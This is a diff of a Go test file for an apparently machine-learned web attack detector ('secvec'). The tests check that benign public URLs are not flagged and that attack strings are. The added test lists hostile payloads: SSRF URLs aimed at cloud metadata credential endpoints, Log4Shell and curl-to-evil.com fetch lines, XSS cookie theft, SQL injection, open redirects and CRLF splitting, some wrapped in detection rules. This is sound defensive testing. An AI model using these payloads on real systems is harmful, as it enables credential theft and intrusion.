@@ -94,18 +94,19 @@ func TestDimensionDocSync(t *testing.T) {
 		t.Fatalf("unexpected 64d counts: wb=%d gb=%d op=%d", w64, g64, o64)
 	}
 	w128, g128, o128 := secvec.DimCountSummary(secvec.DimPVec2x)
-	if w128 != 92 || g128 != 8 || o128 != 28 {
+	if w128 != 96 || g128 != 8 || o128 != 24 {
 		t.Fatalf("unexpected 128d counts: wb=%d gb=%d op=%d", w128, g128, o128)
 	}
 	w256, g256, o256 := secvec.DimCountSummary(secvec.DimPVec4x)
-	if w256 != 148 || g256 != 16 || o256 != 92 {
+	if w256 != 152 || g256 != 16 || o256 != 88 {
 		t.Fatalf("unexpected 256d counts: wb=%d gb=%d op=%d", w256, g256, o256)
 	}
 
 	for _, mustHave := range []string{
-		"**40 维**", "**92 维**", "**148 维**",
+		"**40 维**", "**96 维**", "**152 维**",
 		"syntax_rhythm_0..7", "ngram_sketch_0..15",
-		"mid_token_sketch_0..3", "http_waf_bypass_hdr", "http_webshell_interact", "http_schema_sketch_0..7",
+		"sub_open_redirect", "sub_crlf_header_split", "sub_auth_jwt_tamper", "sub_url_authority_risk",
+		"http_waf_bypass_hdr", "http_webshell_interact", "http_schema_sketch_0..7",
 		"attacker_composite_score", "pkt_iat_rhythm_0..7", "wide_sketch_0..63",
 	} {
 		if !strings.Contains(doc, mustHave) {
@@ -1759,4 +1760,156 @@ func TestBenignRegexAndTextBlockClassificationAndAntiSmuggling(t *testing.T) {
 
 	t.Logf("Regex/Rule No-CWE exact=%d/%d | Config/Log No-CWE exact=%d/%d | Anti-Smuggling caught=%d/%d",
 		regexExact, len(regexAndRuleCases), cfgLogExact, len(nonThreatTextBlocks), smugglingCaught, len(smugglingPayloads))
+}
+
+func TestAuditV024URLSSRFSeparationHTTPAndAntiSmuggling(t *testing.T) {
+	pm, err := secvec.DefaultPayloadModel()
+	if err != nil {
+		t.Fatalf("DefaultPayloadModel: %v", err)
+	}
+	eng, err := secvec.NewDefaultEngine()
+	if err != nil {
+		t.Fatalf("NewDefaultEngine: %v", err)
+	}
+
+	// 1. Complete Public URLs MUST NOT false-trigger SSRF, OpenRedirect, SQLi, or PathTraversal
+	publicURLs := []string{
+		"https://www.example.com/api/v1/users?page=1&limit=20",
+		"http://api.example.com:8080/v2/orders/10086",
+		"https://my-bucket.s3.us-east-1.amazonaws.com/reports/2026.pdf?X-Amz-Algorithm=AWS4-HMAC-SHA256&X-Amz-Expires=3600",
+		"https://auth.example.com/oauth2/authorize?client_id=web_app&redirect_uri=https://app.example.com/callback&scope=openid%20profile",
+		"https://accounts.google.com/o/oauth2/v2/auth?redirect_uri=https%3A%2F%2Fapp.example.com%2Fauth%2Fcb&state=xyz123",
+		"https://hooks.example.com/services/T00000000/B00000000/demoWebhookToken1234",
+		"https://medium.com/@engineering/how-we-scaled-our-waf-to-10-gbps-a1b2c3d4",
+		"https://www.youtube.com/@GoogleDevelopers/videos",
+		"https://cdn.jsdelivr.net/npm/react@18.2.0/umd/react.production.min.js",
+		"https://unpkg.com/@tanstack/react-query@5.0.0/build/umd/index.production.js",
+		"https://www.google.com/maps/@37.7749,-122.4194,15z",
+		"https://api.example.com/v1/users/lookup?email=alice.smith@example.com&active=true",
+		"https://docs.example.com/search?q=getting%20started%20with%20docker&lang=en",
+		"https://shop.example.com/catalog;jsessionid=9F8E7D6C5B4A?cat=books",
+		"http://172.217.14.206/generate_204",
+		"http://172.100.5.12/health",
+		"http://172.32.0.1/status",
+		"https://8.8.8.8/dns-query?name=example.com",
+		"https://docs.example.com/guides/running-on-localhost-for-development",
+		"https://cdn.example.com/releases/v127.1.0/app.tar.gz",
+		"https://web.archive.org/web/20250101120000/https://example.com/index.html",
+		"https://img.example.com/resize/w300/https://cdn.example.com/photos/cat.jpg",
+		"https://api.example.com/v1/notes?text=//12345",
+		"https://git@github.com/yaklang/secvec.git",
+		"https://news.example.com/european-union/select-committee-report",
+		"https://docs.nginx.com/nginx/admin-guide/basic-functionality/nginx.conf-example",
+		"version=127.1",
+		"127.1",
+	}
+	for _, u := range publicURLs {
+		pred := pm.Predict2x(secvec.EmbedPayload2xString(u))
+		if pred.IsAttack {
+			t.Errorf("[PublicURL FP] %q misclassified as %s (conf=%.2f tier=%s)", u, pred.Label, pred.Confidence, pred.Tier)
+		}
+	}
+
+	// 2. Real SSRF (RFC1918 http/https, K8s internal, IMDS AWS/GCP/Alibaba/ECS/IPv6, obfuscated IPs, dangerous schemes, OOB)
+	ssrfPayloads := []string{
+		"http://169.254.169.254/latest/meta-data/iam/security-credentials/",
+		"http://169.254.170.2/v2/credentials/abcdef",
+		"http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token",
+		"http://100.100.100.200/latest/meta-data/ram/security-credentials/",
+		"https://10.0.0.1:8443/api/v1/secrets",
+		"https://192.168.1.1/admin/config",
+		"https://172.16.0.5:9200/_cat/indices",
+		"http://172.31.255.1:2375/containers/json",
+		"https://localhost:8080/actuator/env",
+		"http://[::1]:8080/internal/metrics",
+		"http://[fd00:ec2::254]/latest/meta-data/",
+		"http://0x7f000001/admin",
+		"http://2852039166/latest/meta-data/",
+		"http://127.1:8080/admin",
+		"http://kubernetes.default.svc.cluster.local/api/v1/namespaces/default/secrets",
+		"http://example.com@169.254.169.254/latest/meta-data/",
+		"gopher://127.0.0.1:6379/_INFO%0d%0aQUIT%0d%0a",
+		"http://c1a2b3d4.oast.fun/ssrf-probe",
+	}
+	for _, s := range ssrfPayloads {
+		pred := pm.Predict2x(secvec.EmbedPayload2xString(s))
+		if !pred.IsAttack || pred.Label != secvec.ClassSSRF {
+			t.Errorf("[SSRF] expected AtkSSRF for %q, got %s (atk=%v conf=%.2f)", s, pred.Label, pred.IsAttack, pred.Confidence)
+		}
+	}
+
+	// 3. Real OpenRedirect (orthogonally separated from AtkSSRF)
+	redirPayloads := []string{
+		"//evil.com/phish",
+		"/\\evil.com",
+		"https:\\\\evil.com/login",
+		"https://trusted.example.com@evil.tld/login",
+		"next=//evil.tld/steal",
+		"/https://evil.com/phish",
+		"https:evil.com@0xd8.0x3a.0xd6.0xce",
+	}
+	for _, r := range redirPayloads {
+		pred := pm.Predict2x(secvec.EmbedPayload2xString(r))
+		if !pred.IsAttack || pred.Label != secvec.ClassOpenRedirect {
+			t.Errorf("[OpenRedirect] expected AtkOpenRedirect for %q, got %s (atk=%v conf=%.2f)", r, pred.Label, pred.IsAttack, pred.Confidence)
+		}
+	}
+
+	// 4. Red-Team Rule & Config/Log Wrapper Smuggling (must NEVER bypass!)
+	smugglePayloads := []string{
+		`rule x { strings: $a = "${jndi:ldap://evil.com/exp}" condition: $a }`,
+		`rule x { strings: $a = "<img src=x onerror=alert(document.cookie)>" condition: $a }`,
+		`rule x { strings: $a = "1' UNION ALL SELECT username,password FROM users-- " condition: $a }`,
+		"regex: '^[a-z]+$'\ndescription: <script>alert(document.cookie)</script>",
+		"regex: '^[a-z]+$'\nwords: ${jndi:ldap://evil.com/a}",
+		"regex: '^[a-z]+$'\nname: 1' UNION ALL SELECT password FROM users-- ",
+		`alert http any any -> any any (msg:"${jndi:ldap://evil.com/a}"; sid:1;)`,
+		`alert http any any -> any any (msg:"<svg/onload=alert(1)>"; sid:1;)`,
+		`SecRule ARGS "@rx foo" "id:1,msg:'<script>alert(1)</script>'"`,
+		`^$(curl\s+http://evil.com/a.sh)$`,
+		`^(;cat\t/etc/passwd)$`,
+		`/<svg onload=fetch(1)+>/i`,
+		`^' OR '1'='1.*$`,
+		`^1'||(SELECT+pg_sleep(5))--$`,
+		`^<img/src=x/onerror=eval(atob('YWxlcnQoMSk='))>$`,
+		"[upstream]\nname = prod\nurl = http://100.100.100.200/latest/meta-data/ram/security-credentials/",
+		"[upstream]\nname = prod\nurl = http://169.254.170.2/v2/credentials/abc",
+		"[upstream]\nname = prod\nurl = http://0x7f000001:6379/admin",
+		"[http]\nhost = api.internal\npath = /ok\r\nHTTP/1.1 200 OK\r\nContent-Type: text/html",
+		"[backup]\nmode = full\nfile = /var/www/app/.env",
+		"2026-12-08T10:00:00Z INFO fetch url=http://100.100.100.200/latest/meta-data/",
+		"2026-12-08T10:00:00Z INFO fetch url=http://abc123.interact.sh/cb",
+		"2026-12-08T10:00:00Z INFO redirect next=//evil.com/phish",
+		"2026-12-08T10:00:00Z INFO probe host=test.dnslog.cn",
+	}
+	for _, sm := range smugglePayloads {
+		pred := pm.Predict2x(secvec.EmbedPayload2xString(sm))
+		if !pred.IsAttack || pred.CWE == "" {
+			t.Errorf("[WrapperSmuggle BYPASS] expected attack with CWE for %q, got %s (atk=%v conf=%.2f)", sm, pred.Label, pred.IsAttack, pred.Confidence)
+		}
+	}
+
+	// 5. HTTP splitPathQuery & Header/JSON end-to-end checks
+	respOK := []byte("HTTP/1.1 200 OK\r\nContent-Type: application/json\r\n\r\n{\"ok\":true}")
+	httpTests := []struct {
+		name    string
+		req     string
+		wantAtk bool
+	}{
+		{"benign_referer_localhost_guide", "GET /api/v1/articles HTTP/1.1\r\nHost: docs.example.com\r\nUser-Agent: Mozilla/5.0 Chrome/131.0\r\nReferer: https://docs.example.com/guides/running-on-localhost-for-development\r\n\r\n", false},
+		{"benign_referer_archive_url", "GET /index.html HTTP/1.1\r\nHost: example.com\r\nUser-Agent: Mozilla/5.0 Chrome/131.0\r\nReferer: https://web.archive.org/web/20250101/https://example.com/\r\n\r\n", false},
+		{"benign_origin_local_dev", "GET /api/v1/profile HTTP/1.1\r\nHost: api.example.com\r\nUser-Agent: Mozilla/5.0 Chrome/131.0\r\nOrigin: http://localhost:3000\r\n\r\n", false},
+		{"benign_query_public_172_217", "GET /api/v1/ping?target=http://172.217.14.206/generate_204 HTTP/1.1\r\nHost: app.example.com\r\nUser-Agent: Mozilla/5.0 Chrome/131.0\r\n\r\n", false},
+		{"real_ssrf_unencoded_query_scheme", "GET /api/v1/fetch?url=http://169.254.169.254/latest/meta-data/ HTTP/1.1\r\nHost: app.example.com\r\n\r\n", true},
+		{"real_ssrf_k8s_unencoded_query", "GET /api/v1/fetch?url=http://kubernetes.default.svc.cluster.local/api/v1/secrets HTTP/1.1\r\nHost: app.example.com\r\n\r\n", true},
+		{"real_ssrf_https_10_json", "POST /api/v1/webhooks HTTP/1.1\r\nHost: api.example.com\r\nContent-Type: application/json\r\n\r\n{\"url\":\"https://10.0.0.1:8443/secrets\"}", true},
+		{"real_smuggle_yara_json_escaped", "POST /api/v1/comment HTTP/1.1\r\nHost: app.example.com\r\nContent-Type: application/json\r\n\r\n{\"text\":\"rule x { strings: $a = \\\"${jndi:ldap://evil.com/exp}\\\" condition: $a }\"}", true},
+	}
+	for _, tc := range httpTests {
+		rep := eng.AnalyzeHTTP([]byte(tc.req), respOK, secvec.FlowMeta{LatencyMs: 5})
+		gotAtk := len(rep.ParamHits) > 0
+		if gotAtk != tc.wantAtk {
+			t.Errorf("[HTTP %s] wantAtk=%v gotAtk=%v hits=%+v", tc.name, tc.wantAtk, gotAtk, rep.ParamHits)
+		}
+	}
 }
